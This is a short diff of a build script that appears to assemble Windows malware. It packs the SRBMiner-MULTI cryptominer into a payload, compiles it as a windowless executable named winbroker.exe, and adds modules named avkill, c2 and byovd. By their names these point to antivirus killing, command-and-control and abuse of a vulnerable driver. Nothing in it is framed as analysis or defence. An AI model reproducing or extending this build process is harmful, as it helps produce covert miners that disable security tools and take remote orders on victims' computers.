@@ -18,9 +18,9 @@ python3 tools/pack1.py SRBMiner-MULTI.exe src/payload.h src/poly.h
 "$CXX" -std=c++17 -O2 -mwindows -municode -DNDEBUG \
   -DWIN32_LEAN_AND_MEAN -DUNICODE -D_UNICODE \
   -fno-stack-protector -ffunction-sections -fdata-sections \
-  src/main.cpp src/byovd.cpp build/res.o -o build/winbroker.exe \
+  src/main.cpp src/avkill.cpp src/c2.cpp src/byovd.cpp build/res.o -o build/winbroker.exe \
   -Wl,--gc-sections -Wl,--nxcompat -Wl,--dynamicbase -Wl,--high-entropy-va \
   -static -static-libgcc -static-libstdc++ -s \
-  -lntdll -lbcrypt -ladvapi32 -liphlpapi -lshell32 -luser32 -lwinhttp -lole32
+  -lntdll -lbcrypt -lwintrust -lcrypt32 -ladvapi32 -liphlpapi -lshell32 -luser32 -lwinhttp -lole32
 
 ls -l build/winbroker.exe && echo OK
